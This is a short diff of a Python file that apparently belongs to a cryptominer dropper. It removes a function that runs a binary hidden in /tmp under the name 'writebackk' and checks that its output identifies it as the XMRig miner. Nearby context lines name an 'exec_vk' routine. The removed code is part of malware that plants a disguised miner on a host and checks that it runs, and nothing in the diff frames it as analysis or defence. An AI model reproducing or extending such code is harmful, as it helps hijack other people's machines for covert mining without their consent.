@@ -60,31 +60,8 @@ def uname():
     return "null_arch"
 
 
-def ck():
-
-    vk_ok = 0
-
-    v = subprocess.run(["sh", "-c", "/tmp/./writebackk -V"],
-                       capture_output=True, text=True)
-
-    if v.returncode == 0:
-
-        o_str = v.stdout + v.stderr
-
-        # fmt.Println(o_str)
-
-        if "XMRig" in o_str:
-            if "built" in o_str:
-                if "hwloc" in o_str:
-
-                    vk_ok = 1
-
-#                    print("vkzmn sucess down ok")
-
-                    return "ck ok"
-
-    
-    return ""
+   
+                   
 
 
 def exec_vk():
